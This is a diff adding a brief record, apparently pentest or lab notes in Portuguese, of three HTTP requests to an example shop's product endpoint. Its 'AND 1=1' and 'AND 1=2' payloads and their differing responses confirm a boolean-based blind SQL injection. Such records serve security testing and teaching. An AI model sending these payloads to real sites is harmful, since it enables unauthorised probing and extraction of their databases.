@@ -1,0 +1,12 @@
+# controle
+GET /produto?id=1 HTTP/1.1
+Host: loja.exemplo.test
+-> 200, 1432 bytes, "Caneca azul"
+
+# verdadeiro
+GET /produto?id=1%20AND%201=1 HTTP/1.1
+-> 200, 1432 bytes, "Caneca azul"
+
+# falso
+GET /produto?id=1%20AND%201=2 HTTP/1.1
+-> 200, 311 bytes, "Nenhum produto encontrado"
